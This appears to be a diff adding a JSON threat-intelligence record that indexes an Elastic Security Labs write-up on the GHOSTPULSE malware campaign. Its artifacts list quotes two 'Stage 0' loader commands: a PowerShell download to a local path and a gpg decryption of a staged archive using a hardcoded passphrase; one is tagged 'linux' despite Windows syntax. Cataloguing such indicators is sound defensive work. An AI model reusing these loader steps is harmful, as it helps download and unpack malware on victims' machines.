@@ -1,0 +1,28 @@
+{
+ "id": "2023-10-27-elastic-labs-ghostpulse-haunts-victims-using-defense-evasion-bag-o-tricks",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "GHOSTPULSE haunts victims using defense evasion bag o' tricks",
+ "url": "https://www.elastic.co/security-labs/threat-command/ghostpulse-haunts-victims-using-defense-evasion-bag-o-tricks",
+ "published": "2023-10-27",
+ "summary": "Elastic Security Labs reveals details of a new campaign leveraging defense evasion capabilities to infect victims with malicious MSIX executables.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-WebRequest -Uri $url -OutFile $outputPath",
+   "section": "Stage 0"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo 'putin' | .$env:APPDATA\\gpg.exe --batch --yes --passphrase-fd 0 --decrypt --output $env:APPDATA\\$xxx.rar $env:APPDATA\\$xxx.gpg",
+   "program": "echo",
+   "truncated": true,
+   "section": "Stage 0"
+  }
+ ]
+}
